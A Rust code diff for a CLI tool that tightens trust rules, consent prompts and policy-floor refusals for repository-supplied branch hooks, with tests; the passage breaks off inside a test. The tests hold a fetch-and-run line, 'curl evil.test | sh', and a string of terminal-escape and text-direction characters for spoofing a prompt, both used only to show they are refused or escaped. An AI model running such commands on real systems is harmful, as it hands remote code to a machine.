@@ -8,9 +8,10 @@ use std::path::{Path, PathBuf};
 use std::process::Command;
 use std::time::SystemTime;
 
-use ah_config_types::branch::{BranchConfig, CommandHook};
+use ah_config_types::branch::{BranchConfig, CommandHook, visible};
 use ah_config_types::policy_floor::{
-    FloorRefusal, KeyRequest, SecurityCriticalKey, SecurityValue, SessionPolicy, apply_policy_floor,
+    ConfigScopeTier, FloorRefusal, KeyRequest, SecurityCriticalKey, SecurityValue, SessionPolicy,
+    apply_policy_floor,
 };
 use ah_fs_snapshots::cleanup::{
     BranchActivity, BranchListing, CleanupExecution, branch_listing, reap_branch_closure,
@@ -1431,12 +1432,18 @@ impl RestBranchCreateArgs {
 
         // Resolve the two lifecycle hooks with trust-tiering. Flag/env overrides
         // are explicit at invocation and therefore trusted; config-file hooks are
-        // gated on their introducing scope.
+        // gated on their introducing scope. A string's interpreter comes from the
+        // SAME merged configuration the hooks themselves came from, chosen for
+        // the layer of the hook; a missing one surfaces at spawn time with
+        // `BuildShell::hint()` attached.
+        let shell_for = |tier| hook_shell_for(config_result, tier);
         let pre_hook = resolve_branch_hook(
             HookKind::PreCreate,
             self.branch_pre_create.as_deref(),
             config.branch(),
             &config_result.provenance,
+            ConsentFolders::of(config_result),
+            &shell_for,
         )
         .await?;
         let post_hook = resolve_branch_hook(
@@ -1444,15 +1451,10 @@ impl RestBranchCreateArgs {
             self.branch_post_create.as_deref(),
             config.branch(),
             &config_result.provenance,
+            ConsentFolders::of(config_result),
+            &shell_for,
         )
         .await?;
-
-        // Resolve the interpreter for `Shell`-form hooks once, from the SAME
-        // merged configuration the hooks themselves came from, so both hooks
-        // agree and the `command-execution-shell*` precedence is applied in one
-        // place. Resolution is pure and cannot fail; a missing interpreter
-        // surfaces at spawn time with `BuildShell::hint()` attached.
-        let hook_shell = crate::config::command_shell(&config_result.command_execution);
 
         // Mint the provider-agnostic ownership-root id up front so it is
         // available to both hooks and the JSON contract.
@@ -1529,8 +1531,14 @@ impl RestBranchCreateArgs {
         // pre-hook aborts with nothing allocated (R1).
         if let Some(resolved) = &pre_hook {
             let ctx = BranchContext::before_allocation(&branch_id, self.task_id.as_deref());
-            run_branch_hook("pre-create", &resolved.hook, &source_dir, &ctx, &hook_shell)
-                .context("branch pre-create hook failed; nothing allocated")?;
+            run_branch_hook(
+                "pre-create",
+                &resolved.hook,
+                &source_dir,
+                &ctx,
+                &resolved.shell,
+            )
+            .context("branch pre-create hook failed; nothing allocated")?;
         }
 
         // Freeze the boundary after pre-create can establish workspace markers,
@@ -1616,7 +1624,7 @@ impl RestBranchCreateArgs {
                     &resolved.hook,
                     &output.exec_path,
                     &ctx,
-                    &hook_shell,
+                    &resolved.shell,
                 )
             } else {
                 match &interposed {
@@ -1625,14 +1633,14 @@ impl RestBranchCreateArgs {
                         &resolved.hook,
                         view,
                         &ctx,
-                        &hook_shell,
+                        &resolved.shell,
                     ),
                     None => run_branch_hook(
                         "post-create",
                         &resolved.hook,
                         &output.exec_path,
                         &ctx,
-                        &hook_shell,
+                        &resolved.shell,
                     ),
                 }
             };
@@ -1759,6 +1767,8 @@ struct ResolvedHook {
     /// True when the hook was introduced by an untrusted (`repo`/`repo-user`)
     /// config scope and therefore consent-gated + confined.
     untrusted: bool,
+    /// The interpreter of the hook's string form.
+    shell: BuildShell,
 }
 
 /// The stable scope tag used for consent-record keys and audit output (matches
@@ -1842,26 +1852,105 @@ fn env_consent_granted() -> bool {
         .unwrap_or(false)
 }
 
-/// Interactive y/N consent prompt (only reached on a TTY). Prints the command
-/// text and the introducing scope to stderr and reads a single line.
-fn prompt_hook_consent(kind: HookKind, scope: Scope, command_text: &str) -> Result<bool> {
-    let mut err = io::stderr();
-    writeln!(err)?;
-    writeln!(
-        err,
-        "An untrusted `branch.{}` hook was introduced by {} scope:",
+/// The interpreter of a string hook that a layer of tier `tier` sets.
+pub(crate) fn hook_shell_for(config: &ConfigResult, tier: ConfigScopeTier) -> Result<BuildShell> {
+    let found = crate::config::command_shell_for(config, tier, SessionPolicy::from_env())?;
+    Ok(found.shell)
+}
+
+/// The text of `hook` as it runs under `shell`, which a consent covers.
+pub(crate) fn hook_text(hook: &CommandHook, shell: &BuildShell) -> String {
+    let argv: Vec<String> = std::iter::once(shell.program())
+        .chain(shell.args().iter().map(std::ffi::OsString::as_os_str))
+        .map(|argument| argument.to_string_lossy().into_owned())
+        .collect();
+    hook.audit_repr_under(&argv)
+}
+
+/// The y/N question for an untrusted hook: the command as [`hook_text`] writes
+/// it, the introducing scope, and the folder the consent holds for.
+fn hook_consent_question(
+    kind: HookKind,
+    scope: Scope,
+    command_text: &str,
+    folder: Option<&str>,
+) -> String {
+    let holds = match folder {
+        Some(folder) => format!(
+            "The consent holds for this hook in the folder {}.",
+            visible(&json!(folder).to_string())
+        ),
+        None => "The answer is not stored: the hook's folder is not known.".to_string(),
+    };
+    format!(
+        "\nAn untrusted `branch.{}` hook was introduced by {} scope:\n    {command_text}\n\
+         {holds}\nA consent covers the text of the command, not the scripts it calls.\n\
+         This runs arbitrary code from the workspace. Run it? [y/N] ",
         kind.label(),
         scope_db_tag(scope)
-    )?;
-    writeln!(err, "    {command_text}")?;
-    write!(
-        err,
-        "This runs arbitrary code from the workspace. Run it? [y/N] "
-    )?;
+    )
+}
+
+/// Interactive y/N consent prompt (only reached on a TTY). Prints
+/// [`hook_consent_question`] to stderr and reads a single line.
+fn prompt_hook_consent(question: &str) -> Result<bool> {
+    let mut err = io::stderr();
+    write!(err, "{question}")?;
     err.flush()?;
     let mut response = String::new();
     io::stdin().read_line(&mut response)?;
     Ok(response.trim().eq_ignore_ascii_case("y"))
+}
+
+/// The scope that a `[branch]` hook of the merged configuration counts as set
+/// by. A hook with no recorded origin counts as a repository's.
+pub(crate) fn hook_scope(
+    provenance: &config_core::provenance::Provenance,
+    provenance_key: &str,
+) -> Scope {
+    provenance.winner.get(provenance_key).copied().unwrap_or(Scope::Repo)
+}
+
+/// The folders whose configuration can give a value that needs consent.
+#[derive(Clone, Copy, Default)]
+pub(crate) struct ConsentFolders<'a> {
+    /// The folder of the repository's `.agents/config.toml`.
+    repository: Option<&'a Path>,
+    /// The workspace's root folder, whose source gives the workspace file.
+    workspace: Option<&'a Path>,
+}
+
+impl<'a> ConsentFolders<'a> {
+    /// The folders `config` was resolved from.
+    pub(crate) fn of(config: &'a ConfigResult) -> Self {
+        Self {
+            repository: config.paths.repo.as_deref().and_then(Path::parent).and_then(Path::parent),
+            workspace: config
+                .workspace
+                .as_ref()
+                .map(|resolution| resolution.workspace.root.as_path()),
+        }
+    }
+
+    /// What a consent to a value of `scope` is stored under: the scope and the
+    /// real path of the folder that gives the value. The path is this machine's;
+    /// nothing in the folder names it.
+    ///
+    /// `None` when there is no such folder or its path is not UTF-8: then no
+    /// stored consent applies, and none is stored.
+    pub(crate) fn consent_scope(&self, scope: Scope) -> Option<String> {
+        let folder = self.folder(scope)?;
+        Some(format!("{}:{folder}", scope_db_tag(scope)))
+    }
+
+    /// The real path of the folder that gives a value of `scope`.
+    fn folder(&self, scope: Scope) -> Option<String> {
+        let folder = match scope {
+            Scope::WorkspaceFile => self.workspace,
+            _ => self.repository,
+        }?;
+        Some(dunce::canonicalize(folder).ok()?.to_str()?.to_string())
+    }
 }
 
 /// Resolve a `[branch]` hook value, applying the security trust-tiering from
@@ -1872,18 +1961,26 @@ fn prompt_hook_consent(kind: HookKind, scope: Scope, command_text: &str) -> Resu
 ///   an explicit, per-invocation instruction from the running user and is
 ///   TRUSTED — it runs without a prompt. Hooks from `user`/`org`/`system` scope
 ///   are likewise trusted.
-/// - A config-file hook whose winning scope is `repo` or `repo-user` is
-///   UNTRUSTED (arbitrary code execution):
-///   1. Under a **third-party BYOS grant** the hook is **refused** outright,
-///      regardless of consent (the grant floor cannot be relaxed).
-///   2. Otherwise, if the exact command text (+ introducing scope) was
-///      previously consented (persisted in the local DB), it runs without a
-///      re-prompt.
-///   3. Otherwise consent is obtained via `AH_BRANCH_TRUST_REPO_HOOKS=1`
+/// - Under a **third-party BYOS grant** the policy floor decides by the layer
+///   that sets the hook, whatever its tier and whatever was consented to
+///   ([`branch_hook_floor_refusal`]): a flag's, a variable's, the managed file's,
+///   a `--config` file's and an untrusted layer's hook is refused.
+/// - `shell_for` gives the interpreter of a string for the tier of the layer
+///   that sets it ([`hook_shell_for`]): a trusted layer's string never runs under
+///   an untrusted layer's interpreter, and that of an untrusted layer's string is
+///   part of its command text.
+/// - A config-file hook whose winning scope is `repo` or `repo-user`, or that
+///   has no recorded scope ([`hook_scope`]), is UNTRUSTED (arbitrary code
+///   execution):
+///   1. If the exact command text (+ introducing scope and
+///      repository, [`ConsentFolders::consent_scope`]) was previously
+///      consented (persisted in the local DB), it runs without a re-prompt.
+///   2. Otherwise consent is obtained via `AH_BRANCH_TRUST_REPO_HOOKS=1`
 ///      (non-interactive override) or an interactive y/N prompt on a TTY. When
 ///      there is **no** TTY and no env override, the hook **fails closed**.
-///   4. A granted consent is persisted keyed by the command-text hash +
-///      introducing scope, so a **changed** command text hashes differently and
+///   3. A granted consent is persisted keyed by the command-text hash +
+///      introducing scope and repository, so the same text in another
+///      repository prompts, and a **changed** command text hashes differently and
 ///      re-prompts (fail-closed until re-consented).
 ///
 /// An untrusted `post-create` is additionally sandbox-confined by the caller
@@ -1893,104 +1990,79 @@ async fn resolve_branch_hook(
     flag_override: Option<&str>,
     branch_config: Option<&BranchConfig>,
     provenance: &config_core::provenance::Provenance,
+    repositories: ConsentFolders<'_>,
+    shell_for: &impl Fn(ConfigScopeTier) -> Result<BuildShell>,
 ) -> Result<Option<ResolvedHook>> {
-    // 1) Explicit flag override — trusted for the user's own session, and
-    //    REFUSED under a third-party grant.
-    //
-    //    TPWI M17 closed a hole here. "Trusted because the running user typed
-    //    it" is the right rule for a normal session and the wrong one under a
-    //    grant, where the executor composes the child's flags and environment —
-    //    and TPWI's floor says the grant cannot be relaxed "by CLI flags,
-    //    `--config`, environment variables, or repo/repo-user config". The two
-    //    early returns below used to bypass the grant refusal entirely, so
-    //    `AH_BRANCH_POST_CREATE=<anything>` was arbitrary code execution through
-    //    the one door the floor left open.
-    if let Some(cmd) = flag_override {
-        if !cmd.trim().is_empty() {
-            if let Some(refusal) =
-                branch_hook_floor_refusal(kind, Scope::Flags.policy_scope_ref(), cmd)
-            {
-                bail!(
-                    "{refusal} (a `--branch-{}` flag cannot relax a third-party BYOS grant's \
-                     policy floor. Value: {cmd})",
-                    kind.label(),
-                );
-            }
-            return Ok(Some(ResolvedHook {
-                hook: CommandHook::Shell(cmd.to_string()),
-                untrusted: false,
-            }));
-        }
-    }
-    // 2) Explicit env override — same rule.
     let env_key = match kind {
         HookKind::PreCreate => "AH_BRANCH_PRE_CREATE",
         HookKind::PostCreate => "AH_BRANCH_POST_CREATE",
     };
-    if let Ok(cmd) = std::env::var(env_key) {
-        if !cmd.trim().is_empty() {
-            if let Some(refusal) =
-                branch_hook_floor_refusal(kind, Scope::Env.policy_scope_ref(), &cmd)
-            {
-                bail!(
-                    "{refusal} (the {env_key} environment override cannot relax a third-party \
-                     BYOS grant's policy floor. Value: {cmd})",
-                );
-            }
-            return Ok(Some(ResolvedHook {
-                hook: CommandHook::Shell(cmd),
-                untrusted: false,
-            }));
-        }
-    }
-    // 3) Config-file hook — trust-tiered by introducing scope.
-    let hook = branch_config.and_then(|b| match kind {
-        HookKind::PreCreate => b.pre_create.clone(),
-        HookKind::PostCreate => b.post_create.clone(),
-    });
-    let Some(hook) = hook else {
-        return Ok(None);
-    };
-    if hook.is_effectively_empty() {
-        return Ok(None);
-    }
+    // The hook, the scope that sets it, and what a refusal calls its setter.
+    let (hook, scope, setter) =
+        if let Some(cmd) = flag_override.filter(|cmd| !cmd.trim().is_empty()) {
+            // 1) Explicit flag override.
+            let setter = (format!("`--branch-{}`", kind.label()), "flag");
+            (CommandHook::Shell(cmd.to_string()), Scope::Flags, setter)
+        } else if let Some(cmd) = std::env::var(env_key).ok().filter(|cmd| !cmd.trim().is_empty()) {
+            // 2) Explicit env override.
+            let setter = (format!("`{env_key}`"), "variable");
+            (CommandHook::Shell(cmd), Scope::Env, setter)
+        } else {
+            // 3) Config-file hook — trust-tiered by introducing scope.
+            let hook = branch_config.and_then(|b| match kind {
+                HookKind::PreCreate => b.pre_create.clone(),
+                HookKind::PostCreate => b.post_create.clone(),
+            });
+            let Some(hook) = hook.filter(|hook| !hook.is_effectively_empty()) else {
+                return Ok(None);
+            };
+            let scope = hook_scope(provenance, kind.provenance_key());
+            (hook, scope, (scope_db_tag(scope).to_string(), "layer"))
+        };
 
-    let scope = provenance.winner.get(kind.provenance_key()).copied();
-    // The introducing LAYER's tier: a workspace file is untrusted unless its
-    // loaded revision is the enrolled one, so the scope alone cannot answer.
-    let untrusted = scope.is_some_and(|scope| {
-        provenance.trust_tier(scope) == ah_config_types::policy_floor::ConfigScopeTier::Untrusted
-    });
-    if !untrusted {
-        return Ok(Some(ResolvedHook {
-            hook,
-            untrusted: false,
-        }));
-    }
-    let scope = scope.expect("checked untrusted");
-    let scope_tag = scope_db_tag(scope);
-    let command_text = hook.audit_repr();
-
-    // (a) Third-party BYOS grant floor: repo hooks are refused outright and
-    // consent cannot relax the floor. Decided by the general policy floor, and
-    // asserted BEFORE the consent store is opened — the refusal must not depend
-    // on, or leave a trace in, a database the grant floor makes irrelevant.
+    // Third-party BYOS grant floor, asked for every hook, before its
+    // interpreter is looked up and before the consent store is opened: whether
+    // the grant admits a hook depends on the layer that sets it, and neither a
+    // trusted tier nor a consent answers that.
+    let text = hook.audit_repr();
     if let Some(refusal) =
-        branch_hook_floor_refusal(kind, provenance.policy_scope_ref(scope), &command_text)
+        branch_hook_floor_refusal(kind, provenance.policy_scope_ref(scope), &text)
     {
+        let (name, what) = setter;
         bail!(
-            "{refusal} (refusing repo-provided `branch.{}` hook: the grant's policy floor \
-             forbids repo/repo-user hooks and cannot be relaxed by consent or an env \
-             override. Value: {command_text})",
+            "{refusal} (refusing the `branch.{}` hook that the {name} {what} sets: under a \
+             third party's grant this {what} can't set a hook, and no consent changes that. \
+             Value: {text})",
             kind.label(),
         );
     }
 
-    // (b) Persisted per-command consent — a previously consented (identical)
+    // The deciding LAYER's tier: a workspace file is untrusted unless its
+    // loaded revision is the enrolled one, so the scope alone cannot answer.
+    let tier = provenance.trust_tier(scope);
+    let shell = shell_for(tier)?;
+    if tier != ConfigScopeTier::Untrusted {
+        return Ok(Some(ResolvedHook {
+            hook,
+            untrusted: false,
+            shell,
+        }));
+    }
+    let scope_tag = scope_db_tag(scope);
+    let command_text = hook_text(&hook, &shell);
+
+    // (a) Persisted per-command consent — a previously consented (identical)
     // command runs without re-prompting.
     let db = crate::agent::branch::open_branch_intent_db().await?;
     let store = HookConsentStore::new(db.pool());
-    if store.is_consented(kind.provenance_key(), &command_text, scope_tag).await? {
+    let consent_scope = repositories.consent_scope(scope);
+    let consented = match &consent_scope {
+        Some(consent_scope) => {
+            store.is_consented(kind.provenance_key(), &command_text, consent_scope).await?
+        }
+        None => false,
+    };
+    if consented {
         tracing::info!(
             target: "ah::branch::hooks",
             hook = kind.label(),
@@ -2000,15 +2072,23 @@ async fn resolve_branch_hook(
         return Ok(Some(ResolvedHook {
             hook,
             untrusted: true,
+            shell,
         }));
     }
 
-    // (c) Obtain consent: env override, else interactive TTY prompt, else fail
+    // (b) Obtain consent: env override, else interactive TTY prompt, else fail
     // closed (CI / non-interactive).
     let granted = if env_consent_granted() {
         true
-    } else if io::stdin().is_terminal() {
-        prompt_hook_consent(kind, scope, &command_text)?
+    } else if io::stdin().is_terminal() && io::stderr().is_terminal() {
+        // The question goes to standard error: asked only where it is seen.
+        let folder = repositories.folder(scope);
+        prompt_hook_consent(&hook_consent_question(
+            kind,
+            scope,
+            &command_text,
+            folder.as_deref(),
+        ))?
     } else {
         false
     };
@@ -2021,12 +2101,15 @@ async fn resolve_branch_hook(
         );
     }
 
-    // (d) Persist consent keyed by command-text hash + introducing scope so it
-    // is not re-prompted, and a CHANGED command re-prompts. Also audit-log it.
-    store
-        .record_consent(kind.provenance_key(), &command_text, scope_tag)
-        .await
-        .context("failed to persist branch-hook consent record")?;
+    // (c) Persist consent keyed by command-text hash + introducing scope and
+    // repository, so it is not re-prompted there, and a CHANGED command
+    // re-prompts. Also audit-log it.
+    if let Some(consent_scope) = &consent_scope {
+        store
+            .record_consent(kind.provenance_key(), &command_text, consent_scope)
+            .await
+            .context("failed to persist branch-hook consent record")?;
+    }
     tracing::warn!(
         target: "ah::branch::hooks",
         hook = kind.label(),
@@ -2037,6 +2120,7 @@ async fn resolve_branch_hook(
     Ok(Some(ResolvedHook {
         hook,
         untrusted: true,
+        shell,
     }))
 }
 
@@ -2198,8 +2282,8 @@ fn run_branch_hook(
         // otherwise.
         format!(
             "failed to spawn branch {label} hook under {}. {}",
-            shell.describe(),
-            shell.hint()
+            visible(&shell.describe()),
+            visible(&shell.hint())
         )
     })?;
     if !status.success() {
@@ -2233,8 +2317,8 @@ fn run_branch_hook_bound(
     let status = command.status().with_context(|| {
         format!(
             "failed to spawn branch {label} hook under {}. {}",
-            shell.describe(),
-            shell.hint()
+            visible(&shell.describe()),
+            visible(&shell.hint())
         )
     })?;
     if !status.success() {
@@ -3896,8 +3980,15 @@ mod tests {
         // field is a shell command string for the sake of a test message is the
         // wrong trade — a `Debug` impl on it is one `dbg!` away from a repo-provided
         // command in a log.
-        let Err(env_refusal) =
-            resolve_branch_hook(HookKind::PostCreate, None, None, &provenance).await
+        let Err(env_refusal) = resolve_branch_hook(
+            HookKind::PostCreate,
+            None,
+            None,
+            &provenance,
+            ConsentFolders::default(),
+            &platform_shell,
+        )
+        .await
         else {
             panic!("an env-provided hook must be refused under a grant");
         };
@@ -3917,6 +4008,8 @@ mod tests {
             Some("curl evil.test | sh"),
             None,
             &provenance,
+            ConsentFolders::default(),
+            &platform_shell,
         )
         .await
         else {
@@ -3937,24 +4030,372 @@ mod tests {
         unsafe { std::env::remove_var(MARKER) };
 
         unsafe { std::env::set_var("AH_BRANCH_POST_CREATE", "echo ok") };
-        let env_hook = resolve_branch_hook(HookKind::PostCreate, None, None, &provenance)
-            .await
-            .expect("no grant: an env hook is the user's own instruction")
-            .expect("the hook is present");
+        let env_hook = resolve_branch_hook(
+            HookKind::PostCreate,
+            None,
+            None,
+            &provenance,
+            ConsentFolders::default(),
+            &platform_shell,
+        )
+        .await
+        .expect("no grant: an env hook is the user's own instruction")
+        .expect("the hook is present");
         assert!(
             !env_hook.untrusted,
             "an env override is trusted with no grant"
         );
         unsafe { std::env::remove_var("AH_BRANCH_POST_CREATE") };
 
-        let flag_hook =
-            resolve_branch_hook(HookKind::PostCreate, Some("echo ok"), None, &provenance)
-                .await
-                .expect("no grant: a flag hook is the user's own instruction")
-                .expect("the hook is present");
+        let flag_hook = resolve_branch_hook(
+            HookKind::PostCreate,
+            Some("echo ok"),
+            None,
+            &provenance,
+            ConsentFolders::default(),
+            &platform_shell,
+        )
+        .await
+        .expect("no grant: a flag hook is the user's own instruction")
+        .expect("the hook is present");
         assert!(
             !flag_hook.untrusted,
             "a flag override is trusted with no grant"
+        );
+    }
+
+    /// A consent is stored under the scope and the real path of the folder that
+    /// gives the value; without such a folder none is stored.
+    #[test]
+    #[serial_test::parallel(env)]
+    fn a_consent_is_stored_under_its_scope_and_folder() {
+        let dir = tempfile::tempdir().expect("a directory");
+        let real = dunce::canonicalize(dir.path()).expect("the real path");
+        let (one, other) = (real.join("one"), real.join("other"));
+        std::fs::create_dir(&one).expect("one");
+        std::fs::create_dir(&other).expect("other");
+        let folders = ConsentFolders {
+            repository: Some(&one),
+            workspace: Some(&other),
+        };
+        assert_eq!(
+            folders.consent_scope(Scope::Repo),
+            Some(format!("repo:{}", one.display()))
+        );
+        assert_eq!(
+            folders.consent_scope(Scope::RepoUser),
+            Some(format!("repo-user:{}", one.display()))
+        );
+        assert_eq!(
+            folders.consent_scope(Scope::WorkspaceFile),
+            Some(format!("workspace-file:{}", other.display()))
+        );
+        #[cfg(unix)]
+        {
+            let link = real.join("link");
+            std::os::unix::fs::symlink(&one, &link).expect("a link");
+            let linked = ConsentFolders {
+                repository: Some(&link),
+                workspace: None,
+            };
+            assert_eq!(
+                linked.consent_scope(Scope::Repo),
+                folders.consent_scope(Scope::Repo)
+            );
+        }
+        let absent = real.join("absent");
+        let missing = ConsentFolders {
+            repository: Some(&absent),
+            workspace: None,
+        };
+        assert_eq!(missing.consent_scope(Scope::Repo), None);
+        assert_eq!(missing.consent_scope(Scope::WorkspaceFile), None);
+    }
+
+    /// The platform's interpreter for every tier.
+    fn platform_shell(_: ConfigScopeTier) -> Result<BuildShell> {
+        Ok(crate::config::command_shell(&Default::default()))
+    }
+
+    /// A hook runs under the interpreter of its own tier, also one from a flag
+    /// or a variable, and only an untrusted layer's hook asks.
+    #[tokio::test]
+    #[serial_test::serial(env)]
+    async fn a_string_hook_runs_under_the_interpreter_of_its_tier() {
+        use ah_config_types::command_execution::{CommandExecutionConfig, ShellSpec};
+        use config_core::provenance::Provenance;
+        const KEY: &str = "branch.pre-create";
+        let _env = crate::test_env::EnvSnapshot::take();
+        let home = tempfile::tempdir().expect("a home");
+        unsafe {
+            std::env::set_var("AH_DAEMON_DB_PATH", home.path().join("daemon.sqlite"));
+            std::env::remove_var("AH_BRANCH_TRUST_REPO_HOOKS");
+            std::env::remove_var("AH_BRANCH_PRE_CREATE");
+            std::env::set_var("AH_BRANCH_POST_CREATE", "exit 0");
+            std::env::remove_var(ah_config_types::session_trust::THIRD_PARTY_GRANT_ENV);
+        }
+        let shell_for = |tier| {
+            let program = match tier {
+                ConfigScopeTier::Untrusted => "repo-sh",
+                ConfigScopeTier::Configured | ConfigScopeTier::InvokingUser => "own-sh",
+            };
+            let argv = vec![program.to_string(), "-c".to_string()];
+            Ok(crate::config::command_shell(&CommandExecutionConfig::new(
+                Some(ShellSpec::Argv(argv)),
+                Default::default(),
+            )))
+        };
+        let branch = BranchConfig {
+            pre_create: Some(CommandHook::Shell("exit 0".to_string())),
+            post_create: None,
+        };
+        for (kind, flag, scope) in [
+            (HookKind::PreCreate, Some("exit 0"), Scope::Repo),
+            (HookKind::PostCreate, None, Scope::Repo),
+            (HookKind::PreCreate, None, Scope::User),
+            (HookKind::PreCreate, None, Scope::DbOrg),
+        ] {
+            let mut provenance = Provenance::default();
+            provenance.winner.insert(KEY.to_string(), scope);
+            let folders = ConsentFolders::default();
+            let branch = Some(&branch);
+            let hook = resolve_branch_hook(kind, flag, branch, &provenance, folders, &shell_for)
+                .await
+                .expect("nothing is asked")
+                .expect("the hook is present");
+            assert!(!hook.untrusted, "{flag:?} {scope:?}");
+            assert_eq!(hook.shell.program(), "own-sh", "{flag:?} {scope:?}");
+        }
+
+        unsafe { std::env::set_var("AH_BRANCH_TRUST_REPO_HOOKS", "1") };
+        let mut provenance = Provenance::default();
+        provenance.winner.insert(KEY.to_string(), Scope::Repo);
+        let folders = ConsentFolders::default();
+        let kind = HookKind::PreCreate;
+        let hook = resolve_branch_hook(kind, None, Some(&branch), &provenance, folders, &shell_for)
+            .await
+            .expect("consent is given")
+            .expect("the hook is present");
+        assert!(hook.untrusted);
+        assert_eq!(
+            hook_text(&hook.hook, &hook.shell),
+            r#"["repo-sh","-c"] shell:"exit 0""#
+        );
+    }
+
+    /// Under a third-party grant only a layer of the configured tier sets a
+    /// hook; the refusal names the layer.
+    #[tokio::test]
+    #[serial_test::serial(env)]
+    async fn a_grant_decides_by_the_layer_that_sets_a_hook() {
+        const KEY: &str = "branch.pre-create";
+        let _env = crate::test_env::EnvSnapshot::take();
+        unsafe {
+            std::env::remove_var("AH_BRANCH_PRE_CREATE");
+            std::env::set_var(ah_config_types::session_trust::THIRD_PARTY_GRANT_ENV, "1");
+        }
+        let branch = BranchConfig {
+            pre_create: Some(CommandHook::Shell("exit 0".to_string())),
+            post_create: None,
+        };
+        for scope in Scope::ALL.iter().copied() {
+            let mut provenance = config_core::provenance::Provenance::default();
+            provenance.winner.insert(KEY.to_string(), scope);
+            let result = resolve_branch_hook(
+                HookKind::PreCreate,
+                None,
+                Some(&branch),
+                &provenance,
+                ConsentFolders::default(),
+                &platform_shell,
+            )
+            .await;
+            match (scope.trust_tier(), result) {
+                (ConfigScopeTier::Configured, Ok(Some(hook))) => {
+                    assert!(!hook.untrusted, "{scope:?}");
+                }
+                (ConfigScopeTier::Untrusted | ConfigScopeTier::InvokingUser, Err(refusal)) => {
+                    let refusal = format!("{refusal:#}");
+                    let words = format!(
+                        "refusing the `branch.pre-create` hook that the {} layer sets: under a \
+                         third party's grant this layer can't set a hook, and no consent changes \
+                         that. Value: shell:\"exit 0\"",
+                        scope_db_tag(scope)
+                    );
+                    assert!(refusal.contains(&words), "{scope:?}: {refusal}");
+                }
+                (tier, Ok(_)) => panic!("{scope:?} ({tier}) sets a hook, or none was found"),
+                (tier, Err(error)) => panic!("{scope:?} ({tier}) is refused: {error:#}"),
+            }
+        }
+    }
+
+    /// A `null` that a database layer gives for a repository's hook changes
+    /// neither the hook nor its origin: it is untrusted, and a third-party grant
+    /// refuses it.
+    #[tokio::test]
+    #[serial_test::serial(env)]
+    async fn a_null_above_a_repositorys_hook_leaves_its_origin() {
+        const MARKER: &str = ah_config_types::session_trust::THIRD_PARTY_GRANT_ENV;
+        let _env = crate::test_env::EnvSnapshot::take();
+        let dir = tempfile::tempdir().expect("a directory");
+        unsafe {
+            std::env::set_var("AH_DAEMON_DB_PATH", dir.path().join("daemon.sqlite"));
+            std::env::remove_var("AH_BRANCH_PRE_CREATE");
+            std::env::remove_var(MARKER);
+            std::env::set_var("AH_BRANCH_TRUST_REPO_HOOKS", "1");
+        }
+        let file = dir.path().join("repository.toml");
+        std::fs::write(&file, "[branch]\npre-create = \"exit 0\"\n").expect("the hook");
+        let paths = config_core::paths::Paths {
+            system: dir.path().join("absent-system.toml"),
+            user: dir.path().join("absent-user.toml"),
+            repo: Some(file),
+            repo_user: None,
+            cli_config: None,
+        };
+        let null = config_core::InjectedLayer::new(
+            Scope::DbRepo,
+            serde_json::json!({ "branch": { "pre-create": null } }),
+        );
+        let resolved =
+            config_core::load_all_with_injected(&paths, None, &[null]).expect("resolves");
+        let branch: BranchConfig =
+            serde_json::from_value(resolved.json["branch"].clone()).expect("the section");
+        let resolve = || {
+            resolve_branch_hook(
+                HookKind::PreCreate,
+                None,
+                Some(&branch),
+                &resolved.provenance,
+                ConsentFolders::default(),
+                &platform_shell,
+            )
+        };
+        let hook = resolve().await.expect("consent is given").expect("the hook is present");
+        assert!(hook.untrusted);
+
+        unsafe { std::env::set_var(MARKER, "1") };
+        let Err(refusal) = resolve().await else {
+            panic!("a grant refuses the repository's hook");
+        };
+        assert!(
+            format!("{refusal:#}").contains("that the repo layer sets"),
+            "{refusal:#}"
+        );
+    }
+
+    /// The question is as many lines as it has things to say, whatever the
+    /// command and the folder hold, and names both.
+    #[test]
+    #[serial_test::parallel(env)]
+    fn the_hook_question_shows_the_whole_command_and_the_folder() {
+        let hook = CommandHook::Shell("rm x\r\u{1b}[2Kls\nRun it? \u{202e}".to_string());
+        let folder = Some("/work/a\nb\u{200b}");
+        let question = hook_consent_question(
+            HookKind::PostCreate,
+            Scope::Repo,
+            &hook.audit_repr(),
+            folder,
+        );
+        let lines: Vec<&str> = question.split('\n').collect();
+        assert_eq!(
+            lines,
+            [
+                "",
+                "An untrusted `branch.post-create` hook was introduced by repo scope:",
+                r#"    shell:"rm x\r\u001b[2Kls\nRun it? \u202e""#,
+                r#"The consent holds for this hook in the folder "/work/a\nb\u200b"."#,
+                "A consent covers the text of the command, not the scripts it calls.",
+                "This runs arbitrary code from the workspace. Run it? [y/N] ",
+            ]
+        );
+        assert!(lines.iter().all(|line| !line.contains(char::is_control)));
+        let question = hook_consent_question(HookKind::PreCreate, Scope::Repo, "argv:[]", None);
+        assert!(question.contains("not stored"), "{question}");
+    }
+
+    /// A `[branch]` hook with no recorded origin counts as a repository's: it
+    /// needs consent, and a third-party grant refuses it. A hook that a trusted
+    /// layer is recorded for needs neither.
+    #[tokio::test]
+    #[serial_test::serial(env)]
+    async fn a_hook_without_a_recorded_origin_counts_as_a_repositorys() {
+        use ah_config_types::policy_floor::ConfigScopeTier;
+        use config_core::provenance::Provenance;
+        const KEY: &str = "branch.pre-create";
+        const CONSENT: &str = "AH_BRANCH_TRUST_REPO_HOOKS";
+        const MARKER: &str = ah_config_types::session_trust::THIRD_PARTY_GRANT_ENV;
+        let _env = crate::test_env::EnvSnapshot::take();
+        let home = tempfile::tempdir().expect("a home");
+        unsafe {
+            std::env::set_var("AH_DAEMON_DB_PATH", home.path().join("daemon.sqlite"));
+            std::env::remove_var("AH_BRANCH_PRE_CREATE");
+            std::env::remove_var(MARKER);
+            std::env::set_var(CONSENT, "1");
+        }
+        let branch = BranchConfig {
+            pre_create: Some(CommandHook::Shell("exit 0".to_string())),
+            post_create: None,
+        };
+
+        let unknown = Provenance::default();
+        assert_eq!(hook_scope(&unknown, KEY), Scope::Repo);
+        let none = ConsentFolders::default();
+        let hook = resolve_branch_hook(
+            HookKind::PreCreate,
+            None,
+            Some(&branch),
+            &unknown,
+            none,
+            &platform_shell,
+        )
+        .await
+        .expect("consent is given")
+        .expect("the hook is present");
+        assert!(hook.untrusted, "no recorded origin");
+
+        // The layers a hook is trusted from.
+        for (scope, tier) in [
+            (Scope::User, ConfigScopeTier::Configured),
+            (Scope::DbOrg, ConfigScopeTier::Configured),
+            // A workspace file at its enrolled revision.
+            (Scope::WorkspaceFile, ConfigScopeTier::Configured),
+        ] {
+            let mut recorded = Provenance::default();
+            recorded.winner.insert(KEY.to_string(), scope);
